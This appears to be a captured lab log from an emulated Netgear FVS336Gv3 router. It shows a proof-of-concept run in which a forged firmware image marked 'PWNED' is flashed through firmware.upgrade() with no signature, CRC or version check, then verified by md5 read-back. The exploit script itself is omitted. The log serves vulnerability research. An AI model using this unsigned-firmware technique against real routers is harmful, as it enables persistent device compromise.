@@ -1,0 +1,107 @@
+[vm.py] $ date; uptime; netstat -lntp | grep -E ":443|:80 "; cat /proc/mtd
+date; uptime; netstat -lntp | grep -E ":443|:80 "; cat /proc/mtd
+Wed Jan 30 12:00:49 UTC 2013
+ 12:00:49 up 1 min, load average: 0.21, 0.08, 0.02
+echo "@@1 rc=$?"
+tcp        0      0 :::80                   ::%269332724:*          LISTEN      423/httpd
+tcp        0      0 :::443                  ::%269332724:*          LISTEN      423/httpd
+dev:    size   erasesize  name
+mtd0: 00100000 00010000 "block2mtd: /dev/loop0"
+mtd1: 00800000 00010000 "block2mtd: /dev/loop1"
+mtd2: 02000000 00010000 "block2mtd: /dev/loop2"
+mtd3: 00400000 00010000 "block2mtd: /dev/loop3"
+mtd4: 00100000 00010000 "block2mtd: /dev/loop4"
+lab# echo "@@1 rc=$?"
+@@1 rc=0
+lab#
+[vm.py] rc=0
+
+[... terminal echo of the uploaded PoC script poc/emu/poc_firmware_upgrade.sh omitted (verbatim bytes: lab_channel.log) ...]
+
+== [1] emulated flash partitions
+dev:    size   erasesize  name
+mtd0: 00100000 00010000 "block2mtd: /dev/loop0"
+mtd1: 00800000 00010000 "block2mtd: /dev/loop1"
+mtd2: 02000000 00010000 "block2mtd: /dev/loop2"
+mtd3: 00400000 00010000 "block2mtd: /dev/loop3"
+mtd4: 00100000 00010000 "block2mtd: /dev/loop4"
+== [2] forged image: 64-byte header + marker lines + a copy of the vendor busybox
+echo "@@2 rc=$?"
+forged image: 1168024 bytes
+6fd3c1b6654c9da7b0b0dc1cf4fcac49  /tmp/lab-evil.img
+md5 of the bytes after the 64-byte header (what flashappimage writes):
+4be6adc062db561d0ee0a509979c1089  -
+md5 of /dev/mtd2 before the upgrade (first 1167960 bytes):
+ebacbd2d8d1adcee3cde70dacc0e8cee  -
+== [3a] firmware.upgrade() without an admin session (ACCESS_LEVEL unset)
+firmware.upgrade(/tmp/upload/labpoc) returned:	ACCESS_DENIED	ADMIN_REQD
+== [3b] firmware.upgrade() as an authenticated admin session (ACCESS_LEVEL=0)
+cp: can't stat '/pfrm2.0/var.default/httpd.sh': No such file or directory
+    [... 6 more "Error opening /proc/octeon_info" / ledctrl-gpiowrite diagnostics of the Malta lab omitted; complete log: lab_channel.log ...]
+Erased 30539776 bytes from address 0x00000000 in flash
+    [... 9 more "Error opening /proc/octeon_info" / ledctrl-gpiowrite diagnostics of the Malta lab omitted; complete log: lab_channel.log ...]
+Usage:
+setmd hwver <value>
+setmd reginfo <value>
+setmd currimage <value>
+setmd basemac <value>
+    [... 10 more "Error opening /proc/octeon_info" / ledctrl-gpiowrite diagnostics of the Malta lab omitted; complete log: lab_channel.log ...]
+setmd maccnt <value>
+setmd serno <value>
+setmd hwboardid <value>
+setmd ddr_config <value>
+setmd ddr_clock <value>
+setmd version <value>
+setmd cpuinfo <value>
+setmd freq <value>
+setmd ram <value>
+setmd flash <value>
+setmd portw1 <value>
+    [... 11 more "Error opening /proc/octeon_info" / ledctrl-gpiowrite diagnostics of the Malta lab omitted; complete log: lab_channel.log ...]
+setmd portw2 <value>
+setmd wan1_mac <value>
+setmd wan2_mac <value>
+umount: can't forcibly umount /pfrm2.0: Invalid argument
+    [... 615 more "Error opening /proc/octeon_info" / ledctrl-gpiowrite diagnostics of the Malta lab omitted; complete log: lab_channel.log ...]
+firmware.upgrade(/tmp/upload/labpoc) returned:	0
+    [... 630 more "Error opening /proc/octeon_info" / ledctrl-gpiowrite diagnostics of the Malta lab omitted; complete log: lab_channel.log ...]
+lua rc=0 after 7s
+    [... 645 more "Error opening /proc/octeon_info" / ledctrl-gpiowrite diagnostics of the Malta lab omitted; complete log: lab_channel.log ...]
+== [4] device state right after the call
+    [... 646 more "Error opening /proc/octeon_info" / ledctrl-gpiowrite diagnostics of the Malta lab omitted; complete log: lab_channel.log ...]
+dhScript.sh dummy.file eraseall flashappimage lab-evil.img lab-reboot.log logging.db logo.gif pfrm2.0 statusvlan system.db teamf1.cfg.ascii upgrade upgrade.sh upgradeCustom.sh upgradePrep.sh upload
+  423 root     12860 S    /pfrm2.0/sslvpn/bin/httpd
+  424 root      4020 S    /bin/sh /var/sslvpn/var/httpdKeepAlive.sh
+-- reboot stub log --
+76 /sbin/reboot -d 10
+== [5] app partition /dev/mtd2 after the upgrade
+-- first 384 bytes of /dev/mtd2 --
+PWNED-FVS336Gv3-UNSIGNED-IMAGE-0000: no signature, no CRC, no version check
+PWNED-FVS336Gv3-UNSIGNED-IMAGE-0001: no signature, no CRC, no version check
+PWNED-FVS336Gv3-UNSIGNED-IMAGE-0002: no signature, no CRC, no version check
+PWNED-FVS336Gv3-UNSIGNED-IMAGE-0003: no signature, no CRC, no version check
+PWNED-FVS336Gv3-UNSIGNED-IMAGE-0004: no signature, no CRC, no version check
+PWNE
+-- md5 read back from /dev/mtd2 (1167960 bytes) --
+4be6adc062db561d0ee0a509979c1089  -
+-- md5 of the forged image after its 64-byte header --
+4be6adc062db561d0ee0a509979c1089  -
+lab# echo "@@2 rc=$?"
+@@2 rc=0
+lab#
+[vm.py] rc=0
+
+[vm.py] $ ps | grep -c -E "platformd|dhcpd|rvgd|racoon|snmpd|crond" ; ls -la /mnt/tmpfs/upgrade /mnt/tmpfs/flashappimage /mnt/tmpfs/upgradeCustom.sh /tmp/upload/labpoc; dmesg | grep -c SIGSEGV
+ps | grep -c -E "platformd|dhcpd|rvgd|racoon|snmpd|crond" ; ls -la /mnt/tmp
+fs/upgrade /mnt/tmpfs/flashappimage /mnt/tmpfs/upgradeCustom.sh /tmp/upload/labp
+oc; dmesg | grep -c SIGSEGV
+1
+-rwxr-xr-x    1 root     root           853 Jan  1  1970 /mnt/tmpfs/flashappimage
+-rwxr-xr-x    1 root     root         13756 Jan  1  1970 /mnt/tmpfs/upgrade
+-rwxr-xr-x    1 root     root           409 Jan  1  1970 /mnt/tmpfs/upgradeCustom.sh
+-rw-r--r--    1 root     root       1168024 Jan 30 12:00 /tmp/upload/labpoc
+0
+lab# echo "@@3 rc=$?"
+@@3 rc=1
+lab#
+[vm.py] rc=1
